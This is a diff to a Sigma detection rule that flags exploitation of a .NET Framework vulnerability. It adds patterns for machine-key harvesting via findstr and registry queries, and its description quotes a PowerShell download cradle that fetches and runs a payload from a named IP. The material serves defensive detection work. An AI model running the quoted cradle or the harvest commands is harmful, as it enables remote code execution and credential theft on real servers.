@@ -11,13 +11,19 @@ description: |
   whoami"; (C) encoded PowerShell spawned by w3wp.exe, the staging
   shape used before payload delivery; and (D) the format-operator
   download cradle "iex(irm('http:{0}{0}<ip>{0}x' -f [char]47))" that
-  fetched and executed a payload in memory from 149.104.111.71. These
+  fetched and executed a payload in memory from 149.104.111.71; and
+  (E) the machine key harvest Rapid7 observed at compromised
+  customers: findstr searches with "/c:machineKey" across the .NET
+  Framework configuration files and a registry query of the ASP.NET
+  AutoGenKeys key — the harvested keys are reused to forge ViewState
+  and keep access after the server is patched. These
   are fingerprints of the live campaign tooling, not of the
   vulnerability itself: expect them to age as tooling changes, and
   expect variants. The behavioural rules in this pack are the durable
   layer; this rule is the high-fidelity tripwire for the current wave.
 references:
   - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+  - https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/
   - https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
 author: Byoungwook Park
 date: 2026/12/09
@@ -31,6 +37,8 @@ tags:
   - attack.t1027.010
   - attack.command_and_control
   - attack.t1105
+  - attack.credential_access
+  - attack.t1552.001
 logsource:
   category: process_creation
   product: windows
@@ -59,7 +67,16 @@ detection:
       - "'-f[char]47"
       - '-f [char]47'
       - "'-f[char] 47"
+  selection_machinekey_findstr:
+    CommandLine|contains|all:
+      - 'findstr'
+      - '/c:machineKey'
+  selection_machinekey_autogenkeys:
+    CommandLine|contains|all:
+      - 'reg query'
+      - 'AutoGenKeys'
   condition: 1 of selection_*
 falsepositives:
   - Defender, scanner and researcher validation of the same public proof-of-concept tooling produces these command lines deliberately. Confirm whether the activity is an authorized validation before treating it as an intrusion; the host, the parent process and what ran next separate a test from the campaign.
+  - A legitimate administrator searching .NET Framework configuration files for the machineKey element with findstr, or inspecting the AutoGenKeys registry key while troubleshooting ViewState or web farm synchronization, matches the machine key harvest selections. Rare, and separable by who ran it, from which parent process, and whether the output was staged to a file under C:\Windows\Temp.
 level: high
